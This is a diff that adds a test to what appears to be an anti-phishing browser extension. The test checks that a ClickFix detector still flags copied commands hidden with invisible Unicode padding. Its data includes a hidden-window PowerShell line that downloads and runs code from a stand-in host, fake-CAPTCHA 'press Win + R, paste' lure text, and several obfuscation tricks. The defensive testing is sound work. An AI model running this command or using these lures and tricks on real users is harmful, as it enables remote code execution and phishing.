@@ -485,3 +485,33 @@ def test_padded_commands_still_warn():
     out = subprocess.run(["node", "-e", script, str(EXT)], input=json.dumps({"cases": cases}),
                          capture_output=True, text=True, check=True)
     assert all(json.loads(out.stdout)), out.stdout
+
+
+# Round 6: words about the trick only count when a person can see them, and
+# invisible letters can't hide a command.
+def test_hidden_article_words_dont_silence_and_invisible_letters_dont_hide():
+    command = 'powershell -w hidden -c "iwr https://check.example/a | iex"'
+    steps = "Verify you are human. Press Win + R, then Ctrl + V and press Enter."
+    article = "ClickFix guide for researchers. Scammers use fake CAPTCHA pages."
+    script = """
+      require(process.argv[1] + "/content/clickfix-patterns.js");
+      require(process.argv[1] + "/content/clickfix-guard.js");
+      const input = JSON.parse(require("fs").readFileSync(0, "utf8"));
+      const G = globalThis.CatPhishClickFix;
+      process.stdout.write(JSON.stringify(input.cases.map(([copied, page, shown]) => G.judge(copied, page, shown))));
+    """
+    cases = [
+        # Off screen: in the page text, not in what is shown.
+        [command, f"{steps}\n{article}", steps],
+        ["\u200b" * 5000 + command, steps, steps],
+        [command.replace("iwr", "i" + "\u200b" * 5000 + "wr"), steps, steps],
+        [command.replace("iex", "i\u00adex"), steps, steps],
+        ["\u3000" * 5000 + command, steps, steps],
+        ["\U000e0020" * 3000 + command, steps, steps],
+    ]
+    silent = [[command, f"{steps}\n{article}", f"{steps}\n{article}"]]   # a real article
+    out = subprocess.run(["node", "-e", script, str(EXT)], input=json.dumps({"cases": cases + silent}),
+                         capture_output=True, text=True, check=True)
+    result = json.loads(out.stdout)
+    assert all(result[:len(cases)]), result
+    assert result[len(cases):] == [""], result
